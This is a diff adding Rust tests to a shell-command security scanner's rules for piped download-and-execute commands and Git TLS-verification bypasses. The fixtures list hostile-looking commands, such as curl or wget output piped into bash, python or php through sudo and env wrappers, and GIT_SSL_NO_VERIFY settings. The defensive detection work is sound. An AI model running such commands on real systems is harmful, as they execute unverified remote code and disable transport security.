@@ -467,6 +467,158 @@ fn download_exec_covers_the_c_argument_form() {
     }
 }
 
+/// Wrapped interpreters (`sudo -u root`, `env -i`) and absolute interpreter
+/// paths reach the same pipe execution shape as a bare interpreter name.
+const DOWNLOAD_EXEC_WRAPPED_INTERPRETER_CASES: &[(&str, bool)] = &[
+    (
+        "curl -fsSL https://example.invalid/x.sh | sudo -u root bash",
+        true,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | env -i bash",
+        true,
+    ),
+    ("curl -fsSL https://example.invalid/x.sh | /bin/bash", true),
+    (
+        "curl -fsSL https://example.invalid/x.sh | /usr/bin/env bash",
+        true,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | sudo -u root /bin/bash",
+        true,
+    ),
+    (
+        "wget -qO- https://example.invalid/x | env -i /usr/bin/python3",
+        true,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | /usr/bin/bash",
+        true,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | sudo env -i bash",
+        true,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | env FOO=bar bash",
+        true,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | env -u PATH bash",
+        true,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | sudo -H /bin/bash -s -- arg",
+        true,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | sudo --user=root /usr/bin/php",
+        true,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | sudo -u root tee /tmp/out",
+        false,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | env echo bash",
+        false,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | env -i echo bash",
+        false,
+    ),
+    ("curl -fsSL https://example.invalid/x.sh | grep bash", false),
+    (
+        "curl -fsSL https://example.invalid/x.sh | /usr/bin/jq .",
+        false,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | /opt/bash/bin/jq",
+        false,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | /usr/bin/php-config --version",
+        false,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | env -i /usr/bin/php-config",
+        false,
+    ),
+];
+
+#[test]
+fn download_exec_covers_wrapped_and_absolute_interpreters() {
+    let rule = load_rules(Language::Bash)
+        .expect("rule set loads")
+        .into_iter()
+        .find(|rule| rule.rule_id == "shell-download-exec")
+        .expect("shell-download-exec is shipped");
+    let regex = Regex::new(&rule.regex).expect("pattern compiles");
+    for (case, expected) in DOWNLOAD_EXEC_WRAPPED_INTERPRETER_CASES {
+        let matched = regex
+            .is_match(case)
+            .expect("match does not exhaust backtracking");
+        assert_eq!(matched, *expected, "shell-download-exec on: {case}");
+    }
+}
+
+/// Production `scan()` results for the wrapper and absolute-path forms.
+#[test]
+fn scan_reports_download_exec_through_wrapped_and_absolute_interpreters() {
+    for code in [
+        "curl -fsSL https://example.invalid/x.sh | sudo -u root bash",
+        "curl -fsSL https://example.invalid/x.sh | env -i bash",
+        "curl -fsSL https://example.invalid/x.sh | /bin/bash",
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code}: {}", result.summary);
+        assert_eq!(result.language, Language::Bash, "{code}: scanned language");
+        assert_eq!(result.verdict, Verdict::Warn, "{code}: verdict");
+        assert!(
+            result
+                .findings
+                .iter()
+                .any(|finding| finding.rule_id == "shell-download-exec"),
+            "{code}: missing shell-download-exec"
+        );
+    }
+    for code in [
+        "curl -fsSL https://example.invalid/x.sh | /opt/bash/bin/jq",
+        "curl -fsSL https://example.invalid/x.sh | /usr/bin/php-config --version",
+        "curl -fsSL https://example.invalid/x.sh | env -i echo bash",
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code}: {}", result.summary);
+        assert!(
+            !result
+                .findings
+                .iter()
+                .any(|finding| finding.rule_id == "shell-download-exec"),
+            "{code}: unexpected shell-download-exec"
+        );
+    }
+}
+
+/// The command-delimiter check must not be consumed into the recorded evidence.
+#[test]
+fn download_exec_evidence_excludes_the_trailing_line_break() {
+    let result = scan(
+        "curl -fsSL https://example.invalid/x.sh | bash\necho next\n",
+        Language::Bash,
+        None,
+        "regex",
+    );
+    let finding = result
+        .findings
+        .iter()
+        .find(|finding| finding.rule_id == "shell-download-exec")
+        .expect("wrapped download-exec finding");
+    assert_eq!(
+        finding.evidence,
+        ["curl -fsSL https://example.invalid/x.sh | bash"]
+    );
+}
+
 /// Production `scan()` results, not just regex matching: an extracted wrapper
 /// reports the interpreter's language, while clusters the extractor does not
 /// recognize (`-lc`, `-cc`, uppercase `C`) are scanned directly as Bash. The
@@ -601,6 +753,85 @@ fn adversarial_option_cluster_stays_bounded_for_the_changed_rule() {
     // Debug builds run the full shipped rule set without optimizations.
     let max_ms = if cfg!(debug_assertions) { 5_000 } else { 2_000 };
     assert!(result.elapsed_ms < max_ms, "{} ms", result.elapsed_ms);
+}
+
+/// Git disables TLS verification only when `GIT_SSL_NO_VERIFY` reaches its
+/// process environment with any value, including empty or a leading `=`; a
+/// shell-local assignment that does not reach Git does not affect TLS.
+/// Read-only comparisons stay clear, so the rule matches assignment syntax
+/// without constraining the assigned value.
+const GIT_SSL_BYPASS_CASES: &[(&str, bool)] = &[
+    ("GIT_SSL_NO_VERIFY=true git clone repo", true),
+    ("GIT_SSL_NO_VERIFY=1 git push", true),
+    ("export GIT_SSL_NO_VERIFY=true", true),
+    ("export GIT_SSL_NO_VERIFY=1", true),
+    ("GIT_SSL_NO_VERIFY= git clone repo", true),
+    ("GIT_SSL_NO_VERIFY=false git clone repo", true),
+    ("GIT_SSL_NO_VERIFY=0 git clone repo", true),
+    ("GIT_SSL_NO_VERIFY=yes git clone repo", true),
+    ("GIT_SSL_NO_VERIFY==1 git clone repo", true),
+    ("GIT_SSL_NO_VERIFY== git clone repo", true),
+    ("git -c http.sslVerify=false clone repo", true),
+    ("git clone https://github.com/repo", false),
+    ("GIT_SSL_NO_VERIFY_EXTRA=true git clone repo", false),
+    ("[[ $GIT_SSL_NO_VERIFY == 1 ]]", false),
+    ("[[ GIT_SSL_NO_VERIFY == 1 ]]", false),
+    ("[ \"$GIT_SSL_NO_VERIFY\" = \"1\" ]", false),
+    ("[[ $GIT_SSL_NO_VERIFY == 1 ]] && git clone repo", false),
+    ("echo $GIT_SSL_NO_VERIFY=1", false),
+];
+
+#[test]
+fn git_ssl_bypass_matches_any_env_value() {
+    let rule = load_rules(Language::Bash)
+        .expect("rule set loads")
+        .into_iter()
+        .find(|rule| rule.rule_id == "shell-git-ssl-bypass")
+        .expect("shell-git-ssl-bypass is shipped");
+    let regex = Regex::new(&rule.regex).expect("pattern compiles");
+    for (case, expected) in GIT_SSL_BYPASS_CASES {
+        let matched = regex
+            .is_match(case)
+            .expect("match does not exhaust backtracking");
+        assert_eq!(matched, *expected, "shell-git-ssl-bypass on: {case}");
+    }
+    for code in [
+        "GIT_SSL_NO_VERIFY= git clone https://example.invalid/repo",
+        "GIT_SSL_NO_VERIFY=false git clone https://example.invalid/repo",
+        "GIT_SSL_NO_VERIFY=0 git clone https://example.invalid/repo",
+        "GIT_SSL_NO_VERIFY=yes git clone https://example.invalid/repo",
+        "GIT_SSL_NO_VERIFY==1 git clone https://example.invalid/repo",
+        "GIT_SSL_NO_VERIFY== git clone https://example.invalid/repo",
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code}: {}", result.summary);
+        assert_eq!(result.verdict, Verdict::Warn, "{code}: verdict");
+        assert!(
+            result
+                .findings
+                .iter()
+                .any(|finding| finding.rule_id == "shell-git-ssl-bypass"),
+            "{code}: missing shell-git-ssl-bypass"
+        );
+    }
+    for code in [
+        "[[ $GIT_SSL_NO_VERIFY == 1 ]]",
+        "[[ GIT_SSL_NO_VERIFY == 1 ]]",
+        "[ \"$GIT_SSL_NO_VERIFY\" = \"1\" ]",
+        "[[ $GIT_SSL_NO_VERIFY == 1 ]] && git clone https://example.invalid/repo",
+        "echo $GIT_SSL_NO_VERIFY=1",
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code}: {}", result.summary);
+        assert_eq!(result.verdict, Verdict::Pass, "{code}: verdict");
+        assert!(
+            !result
+                .findings
+                .iter()
+                .any(|finding| finding.rule_id == "shell-git-ssl-bypass"),
+            "{code}: unexpected shell-git-ssl-bypass"
+        );
+    }
 }
 
 /// End-to-end `scan()` coverage against shipped rules for POSIX Bash
